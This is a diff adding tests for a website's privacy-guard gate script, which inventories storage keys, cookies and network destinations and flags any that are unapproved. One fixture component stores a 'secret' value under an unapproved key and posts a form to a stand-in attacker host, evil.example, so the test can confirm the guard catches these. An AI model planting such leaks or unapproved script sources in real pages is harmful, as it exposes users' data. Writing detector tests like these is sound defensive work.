@@ -1,5 +1,9 @@
 import { describe, expect, it } from "vitest";
+import { mkdtempSync, mkdirSync, writeFileSync, copyFileSync, symlinkSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
 import { lintCopy } from "../../scripts/gate/claims-lint.mjs";
+import { check, inventory } from "../../scripts/gate/privacy-guard.mjs";
 import { affectedRoutes, globToRe, routeFromPageFile } from "../../scripts/gate/routes.mjs";
 import { copyBlocks } from "../../scripts/gate/copy-text.mjs";
 
@@ -40,6 +44,59 @@ describe("gate: claims lint", () => {
   it("reads JSX text, prose strings and alt text, not imports", () => {
     const blocks = copyBlocks("app/x/page.tsx", `import a from "some module here"; const t = "Plain words here"; export const P = () => <img alt="Alt words here" src="/x y.png" />;`);
     expect(blocks.map((b: { text: string }) => b.text)).toEqual(["Plain words here", "Alt words here"]);
+  });
+});
+
+describe("gate: privacy guard", () => {
+  const items = inventory();
+
+  it("finds storage keys through their constants, cookies, network calls and events", () => {
+    const has = (kind: string, value: string) => items.some((i: { kind: string; value: string }) => i.kind === kind && i.value === value);
+    expect(has("localStorage", "first-phone:choices:v1")).toBe(true);
+    expect(has("sessionStorage", "bsid")).toBe(true);
+    expect(has("cookie", "kw_adult_session")).toBe(true);
+    expect(has("network", "/api/events")).toBe(true);
+    expect(has("network", "https://api.stripe.com${…}")).toBe(true);
+    expect(has("network", "https://plausible.io")).toBe(true);
+    expect(has("analytics", "visit")).toBe(true);
+    expect(has("analytics-field", "sessionId")).toBe(true);
+  });
+
+  it("catches the paths Codex found: aliases, dynamic src, form posts, Supabase destination and context", () => {
+    const root = mkdtempSync(join(tmpdir(), "gate-privacy-"));
+    copyFileSync(join(process.cwd(), "tsconfig.json"), join(root, "tsconfig.json"));
+    symlinkSync(join(process.cwd(), "node_modules"), join(root, "node_modules"));
+    writeFileSync(join(root, "next-env.d.ts"), '/// <reference types="next" />\n');
+    mkdirSync(join(root, "components"));
+    writeFileSync(join(root, "components", "Probe.tsx"), `"use client";
+import { createClient } from "@supabase/supabase-js";
+export function Probe({ endpoint }: { endpoint: string }) {
+  const storage = window.localStorage;
+  storage.setItem("unapproved", "secret");
+  const entries: [string, string][] = [["probe:extra:v1", "x"]];
+  for (const [k, v] of entries) storage.setItem(k, v);
+  createClient("https://unapproved.example", "k");
+  async function act() { "use server"; }
+  return <div><script src={endpoint} /><script src={\`\${endpoint}/script.js\`} /><form action="https://evil.example/post" /><form action={act} /></div>;
+}
+`);
+    const found = inventory(root).map((i: { kind: string; value: string }) => `${i.kind} ${i.value}`);
+    expect(found).toContain("localStorage unapproved");
+    expect(found).toContain("network supabase https://unapproved.example (browser)");
+    expect(found).toContain("network https://evil.example");
+    expect(found.some((f: string) => f.startsWith("network <dynamic <script src> endpoint>"))).toBe(true);
+    expect(found.some((f: string) => f.startsWith("network <dynamic <script src> `${endpoint}/script.js`>"))).toBe(true);
+    expect(found.some((f: string) => f.startsWith("localStorage <dynamic k>") && f.includes("probe:extra:v1"))).toBe(true);
+    expect(found.filter((f: string) => f.includes("act"))).toEqual([]); // a server action is not a URL
+  });
+
+  it("fails anything not on the approved list and spots unused approvals", () => {
+    const result = check(
+      [{ kind: "localStorage", value: "new-key", what: "setItem", at: "x:1" }, { kind: "network", value: "/api/events", what: "fetch", at: "y:1" }],
+      { network: { "/api/events": "ok", "/api/gone": "old" } },
+    );
+    expect(result.unapproved.map((i: { value: string }) => i.value)).toEqual(["new-key"]);
+    expect(result.unused).toEqual(["network: /api/gone"]);
   });
 });
 
